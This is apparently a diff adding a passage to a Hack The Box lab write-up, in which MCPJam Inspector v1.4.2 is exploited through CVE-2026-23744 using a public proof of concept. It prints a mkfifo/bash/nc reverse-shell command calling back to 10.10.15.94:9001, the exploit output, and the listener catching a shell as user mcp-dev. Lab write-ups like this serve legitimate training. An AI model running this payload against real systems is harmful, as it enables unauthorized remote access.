@@ -43,4 +43,47 @@ We can see that at port 6274 there is MCPJam Inspector and at port 8888 (Interna
 
 On the Settings page we found the version of MCPJam (v1.4.2). This version is vulnerable to Remote Code Execution via a simple HTTP request (CVE-2026-23744)
 
+We can use this PoC to exploit it: https://github.com/d3vn0mi/CVE-2026-23744-POC
+
+```
+$ python3 exploit.py -t devhub.htb -p 6274 -c 'rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc 10.10.15.94 9001 > /tmp/f
+'
+
+
+   _____ _   _ _____      ____   ___ ____   __        ____  _____ ______ _  _  _  _
+  / ____| \ | |  ___|    |___ \ / _ \___ \ / /_      |___ \|___ /|____  | || || || |
+ | |    |  \| | |__   ___  __) | | | |__) | '_ \ _____ __) | |_ \   / /| || || || |
+ | |    | . ` |  __| |___||__ <| | | |__ <| (_) |_____|__ < ___) | / / |__   _   _|
+ | |____|_|\__|  |___      ___) | |_| |__) |\___/     ___) |____/ / /     | | | |
+  \_____|     |_____|     |____/ \___/____/           |____/      /_/      |_| |_|
+
+  [ MCP Server Unauthenticated RCE — Proof of Concept ]
+  [ Author: d3vn0mi | For authorised security testing only ]
+
+  [*] Probing devhub.htb:6274 (timeout 30s) ...
+  [+] Target is up and reachable.
+
+  [*] Target URL : http://devhub.htb:6274/api/mcp/connect
+  [*] Command    : rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc 10.10.15.94 9001 > /tmp/f
+
+  [*] Server ID  : rce_exploit
+
+  [*] Sending exploit payload ...
+  [!] Request timed out — command may still have executed.
+  [+] Payload delivered successfully.
+
+  [+] CVE-2026-23744 exploit completed.
+```
+And we got a reverse shell
+
+```
+$ nc -lnvp 9001
+Listening on 0.0.0.0 9001
+
+Connection received on 10.129.10.155 50832
+bash: cannot set terminal process group (1068): Inappropriate ioctl for device
+bash: no job control in this shell
+mcp-dev@devhub:/opt/mcpjam/node_modules/@mcpjam/inspector$
+```
+We are logged as the mcp-dev user, in his home directory there's no flag.
 
